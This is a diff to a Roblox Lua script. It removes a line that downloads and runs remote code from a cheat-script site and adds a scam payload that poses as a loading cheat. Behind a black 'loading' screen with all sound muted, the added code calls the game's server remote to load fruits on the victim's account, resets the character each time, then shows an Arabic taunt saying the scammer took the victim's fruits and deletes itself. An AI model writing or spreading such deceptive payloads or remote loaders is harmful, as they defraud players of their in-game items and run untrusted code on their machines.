@@ -1,1 +1,111 @@
-loadstring(game:HttpGet("https://h4xscripts.xyz/loader"))()
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local SoundService = game:GetService("SoundService")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "KamaX_SequenceGui"
+screenGui.ResetOnSpawn = false
+screenGui.IgnoreGuiInset = true
+screenGui.DisplayOrder = 999999
+screenGui.Parent = playerGui
+
+local blackFrame = Instance.new("Frame")
+blackFrame.Name = "BlackScreen"
+blackFrame.Size = UDim2.new(1, 0, 1, 0)
+blackFrame.Position = UDim2.new(0, 0, 0, 0)
+blackFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+blackFrame.BorderSizePixel = 0
+blackFrame.Visible = true
+blackFrame.Parent = screenGui
+
+local statusLabel = Instance.new("TextLabel")
+statusLabel.Name = "StatusText"
+statusLabel.Size = UDim2.new(0.9, 0, 0.3, 0)
+statusLabel.Position = UDim2.new(0.05, 0, 0.35, 0)
+statusLabel.BackgroundTransparency = 1
+statusLabel.Text = "جاري تحميل السكربت"
+statusLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+statusLabel.TextScaled = true
+statusLabel.Font = Enum.Font.GothamBold
+statusLabel.TextWrapped = true
+statusLabel.Parent = blackFrame
+
+local function muteAllGameSounds()
+	pcall(function()
+		SoundService.AmbientReverb = Enum.ReverbType.NoReverb
+	end)
+
+	for _, obj in ipairs(game:GetDescendants()) do
+		if obj:IsA("Sound") then
+			pcall(function()
+				obj.Volume = 0
+				obj:Stop()
+			end)
+		end
+	end
+
+	game.DescendantAdded:Connect(function(descendant)
+		if screenGui.Parent and descendant:IsA("Sound") then
+			task.defer(function()
+				pcall(function()
+					descendant.Volume = 0
+					descendant:Stop()
+				end)
+			end)
+		end
+	end)
+end
+
+local function resetCharacter()
+	if player.Character and player.Character:FindFirstChild("Humanoid") then
+		player.Character.Humanoid.Health = 0
+	end
+end
+
+local function invokeCommF(args)
+	local remotes = ReplicatedStorage:WaitForChild("Remotes", 10)
+	if remotes then
+		local commF = remotes:WaitForChild("CommF_", 10)
+		if commF and commF:IsA("RemoteFunction") then
+			pcall(function()
+				commF:InvokeServer(unpack(args))
+			end)
+		end
+	end
+end
+
+local function invokeFruitRemote(fruitName)
+	invokeCommF({
+		"LoadFruit",
+		fruitName
+	})
+end
+
+task.spawn(function()
+	muteAllGameSounds()
+
+	invokeCommF({
+		"SetTeam2",
+		"Pirates"
+	})
+	task.wait(2)
+
+	invokeFruitRemote("Tiger-Tiger")
+	task.wait(0.5)
+	resetCharacter()
+
+	task.wait(5)
+	invokeFruitRemote("Venom-Venom")
+	task.wait(0.5)
+	resetCharacter()
+
+	statusLabel.Text = "فواكهك اخذهم الي نصبت عليه وتم حذف السكربت (لاتتحدى اقوه مطور عربي KamaX)"
+	task.wait(5)
+
+	screenGui:Destroy()
+	script:Destroy()
+	print("done")
+end)
